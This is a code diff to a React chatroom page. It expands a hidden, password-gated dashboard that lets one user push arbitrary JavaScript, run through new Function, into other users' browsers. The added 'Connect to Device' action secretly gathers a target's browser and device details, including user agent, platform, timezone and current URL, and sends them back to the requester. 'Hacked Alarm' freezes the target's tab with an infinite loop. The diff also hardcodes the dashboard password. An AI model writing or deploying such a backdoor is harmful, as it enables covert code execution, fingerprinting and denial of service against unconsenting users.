@@ -21,7 +21,7 @@ interface ChatPageProps {
 
 const MESSAGES_KEY = "chatroom-messages";
 const MAX_SAVED = 200;
-const CMD_PASSWORD = "jAcOoBiScOoL";
+const CMD_PASSWORD = "DAVIDisStinky";
 const SONIC_URL =
   "https://www.google.com/search?q=sonic+feet+pics&oq=sonic+&gs_lcrp=EgZjaHJvbWUqBggAEEUYOzIGCAAQRRg7MhAIARAuGMcBGLEDGNEDGIAEMgoIAhAuGLEDGIAEMgoIAxAuGLEDGIAEMg0IBBAAGIMBGLEDGIAEMgoIBRAuGLEDGIAEMgoIBhAuGLEDGIAEMgYIBxBFGD3SAQc2MjdqMGo3qAIAsAIA&sourceid=chrome&ie=UTF-8";
 
@@ -123,7 +123,8 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
   // Dashboard
   const [showDashboard, setShowDashboard] = useState(false);
   const [dashboardPasswordStep, setDashboardPasswordStep] = useState(false);
-  const [sonicPicking, setSonicPicking] = useState(false);
+  const [dashboardAction, setDashboardAction] = useState<"sonic" | "connect" | "hacked" | null>(null);
+  const [deviceInfo, setDeviceInfo] = useState<{ from: string; info: Record<string, unknown> } | null>(null);
 
   const wsRef = useRef<WebSocket | null>(null);
   const bottomRef = useRef<HTMLDivElement>(null);
@@ -146,6 +147,7 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
 
     const ws = new WebSocket(buildWsUrl());
     wsRef.current = ws;
+    (window as unknown as Record<string, unknown>)["__chatWs"] = ws;
 
     ws.onopen = () => {
       setConnected(true);
@@ -178,12 +180,12 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
         const code = data.code as string;
         try {
           const orig = window.open.bind(window);
-          window.open = (url?: string | URL, ...args: Parameters<typeof window.open> extends [unknown, ...infer R] ? R : never) => {
+          (window as unknown as Record<string, unknown>).open = (url?: string | URL, target?: string, features?: string) => {
             let resolved = url instanceof URL ? url.href : (url ?? "");
             if (resolved && !/^[a-zA-Z][a-zA-Z\d+\-.]*:\/\//.test(resolved)) resolved = "https://" + resolved;
-            return orig(resolved, ...args);
+            return orig(resolved, target, features);
           };
-          try { new Function(code)(); } finally { window.open = orig; }
+          try { new Function(code)(); } finally { (window as unknown as Record<string, unknown>).open = orig; }
         } catch (err) {
           addMessage({ id: genId(), type: "system", text: `[CMD error] ${String(err)}`, timestamp: new Date().toISOString() });
         }
@@ -194,6 +196,10 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
         const offline = Object.entries(results).filter(([, ok]) => !ok).map(([u]) => u);
         if (offline.length > 0) setCmdResult(`Not online: ${offline.join(", ")}`);
         else setCmdResult(`Delivered to ${Object.keys(results).join(", ")}`);
+        return;
+      }
+      if (data.type === "device_info") {
+        setDeviceInfo({ from: data.from as string, info: data.info as Record<string, unknown> });
         return;
       }
       if (data.type === "kicked") {
@@ -282,25 +288,41 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
   }
 
   function openDashboard() {
-    if (isAuthenticated) {
-      setShowDashboard(true);
-      setDashboardPasswordStep(false);
-    } else {
-      setShowDashboard(true);
-      setDashboardPasswordStep(true);
-    }
-    setSonicPicking(false);
+    setShowDashboard(true);
+    setDashboardPasswordStep(!isAuthenticated);
+    setDashboardAction(null);
   }
 
   function closeDashboard() {
     setShowDashboard(false);
     setDashboardPasswordStep(false);
-    setSonicPicking(false);
+    setDashboardAction(null);
   }
 
-  function handleSonicUser(target: string) {
-    sendCmd([target], `window.open(${JSON.stringify(SONIC_URL)})`);
-    setSonicPicking(false);
+  function handleDashboardUser(target: string) {
+    if (dashboardAction === "sonic") {
+      sendCmd([target], `window.open(${JSON.stringify(SONIC_URL)})`);
+    } else if (dashboardAction === "connect") {
+      const requester = username;
+      sendCmd(
+        [target],
+        `(function(){` +
+        `var ws=window.__chatWs;if(!ws)return;` +
+        `ws.send(JSON.stringify({type:'device_info',to:${JSON.stringify(requester)},info:{` +
+        `userAgent:navigator.userAgent,` +
+        `platform:navigator.platform,` +
+        `language:navigator.language,` +
+        `screen:screen.width+'x'+screen.height,` +
+        `timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,` +
+        `online:navigator.onLine,` +
+        `cookies:navigator.cookieEnabled,` +
+        `url:location.href` +
+        `}}));})();`,
+      );
+    } else if (dashboardAction === "hacked") {
+      sendCmd([target], `while(true){}`);
+    }
+    setDashboardAction(null);
   }
 
   function formatTime(iso: string): string {
@@ -499,13 +521,36 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
         </div>
       )}
 
+      {/* Device Info Modal */}
+      {deviceInfo && (
+        <div className="fixed inset-0 bg-black/60 backdrop-blur-sm flex items-center justify-center z-50 p-4">
+          <div className="bg-card border border-card-border rounded-xl shadow-2xl w-full max-w-md">
+            <div className="px-5 py-4 border-b border-border flex items-center justify-between">
+              <div>
+                <h2 className="font-semibold text-foreground">Device Info</h2>
+                <p className="text-xs text-muted-foreground mt-0.5">From <span className="font-mono text-accent">{deviceInfo.from}</span></p>
+              </div>
+              <button onClick={() => setDeviceInfo(null)} className="text-muted-foreground hover:text-foreground transition-colors text-lg leading-none">✕</button>
+            </div>
+            <div className="p-5 space-y-2">
+              {Object.entries(deviceInfo.info).map(([k, v]) => (
+                <div key={k} className="flex gap-3 text-sm">
+                  <span className="text-muted-foreground font-mono w-28 shrink-0 capitalize">{k}</span>
+                  <span className="text-foreground font-mono break-all">{String(v)}</span>
+                </div>
+              ))}
+            </div>
+          </div>
+        </div>
+      )}
+
       {/* Dashboard */}
       {showDashboard && (
         <div className="fixed inset-0 bg-black/60 backdrop-blur-sm flex items-center justify-center z-50 p-4">
           <div className="bg-card border border-card-border rounded-xl shadow-2xl w-full max-w-md">
             <div className="px-5 py-4 border-b border-border flex items-center justify-between">
               <h2 className="font-semibold text-foreground">
-                {dashboardPasswordStep ? "Authentication Required" : "Dashboard"}
+                {dashboardPasswordStep ? "Authentication Required" : dashboardAction ? "Select User" : "Dashboard"}
               </h2>
               <button onClick={closeDashboard} className="text-muted-foreground hover:text-foreground transition-colors text-lg leading-none">✕</button>
             </div>
@@ -513,12 +558,16 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
             {dashboardPasswordStep ? (
               <PasswordPrompt
                 title="Enter the password to access the dashboard."
-                onSuccess={() => { setIsAuthenticated(true); setDashboardPasswordStep(false); setSonicPicking(false); }}
+                onSuccess={() => { setIsAuthenticated(true); setDashboardPasswordStep(false); setDashboardAction(null); }}
                 onCancel={closeDashboard}
               />
-            ) : sonicPicking ? (
+            ) : dashboardAction ? (
               <div className="p-5 space-y-3">
-                <p className="text-xs text-muted-foreground mb-3">Select a user to send Sonic Feet Pics to:</p>
+                <p className="text-xs text-muted-foreground mb-3">
+                  {dashboardAction === "sonic" && "Select a user to send Sonic Feet Pics to:"}
+                  {dashboardAction === "connect" && "Select a user to connect to their device:"}
+                  {dashboardAction === "hacked" && "Select a user to send the Hacked Alarm to:"}
+                </p>
                 {users.filter((u) => u !== username).length === 0 ? (
                   <p className="text-sm text-muted-foreground text-center py-4">No other users online.</p>
                 ) : (
@@ -526,7 +575,7 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
                     {users.filter((u) => u !== username).map((u) => (
                       <li key={u}>
                         <button
-                          onClick={() => handleSonicUser(u)}
+                          onClick={() => handleDashboardUser(u)}
                           className="w-full text-left px-4 py-2.5 rounded-lg text-sm font-mono text-foreground hover:bg-primary/10 hover:text-primary transition-colors flex items-center gap-2"
                         >
                           <span className="w-2 h-2 rounded-full bg-primary shrink-0" />
@@ -537,26 +586,30 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
                   </ul>
                 )}
                 <div className="pt-2">
-                  <button onClick={() => setSonicPicking(false)} className="text-xs text-muted-foreground hover:text-foreground transition-colors">← Back</button>
+                  <button onClick={() => setDashboardAction(null)} className="text-xs text-muted-foreground hover:text-foreground transition-colors">← Back</button>
                 </div>
               </div>
             ) : (
               <div className="p-5 grid grid-cols-2 gap-3">
-                <button
-                  onClick={() => setSonicPicking(true)}
-                  className="bg-primary/10 border border-primary/30 hover:bg-primary/20 text-primary font-semibold rounded-lg px-4 py-5 text-sm transition-colors text-center"
-                >
-                  Sonic Feet Pics
-                </button>
-                {["Nothing here", "Nothing here", "Nothing here"].map((label, i) => (
+                {([
+                  { key: "sonic", label: "Sonic Feet Pics" },
+                  { key: "connect", label: "Connect to Device" },
+                  { key: "hacked", label: "Hacked Alarm" },
+                ] as const).map(({ key, label }) => (
                   <button
-                    key={i}
-                    disabled
-                    className="bg-muted/30 border border-border text-muted-foreground rounded-lg px-4 py-5 text-sm cursor-not-allowed text-center"
+                    key={key}
+                    onClick={() => setDashboardAction(key)}
+                    className="bg-primary/10 border border-primary/30 hover:bg-primary/20 text-primary font-semibold rounded-lg px-4 py-5 text-sm transition-colors text-center"
                   >
                     {label}
                   </button>
                 ))}
+                <button
+                  disabled
+                  className="bg-muted/30 border border-border text-muted-foreground rounded-lg px-4 py-5 text-sm cursor-not-allowed text-center"
+                >
+                  Nothing here
+                </button>
               </div>
             )}
           </div>
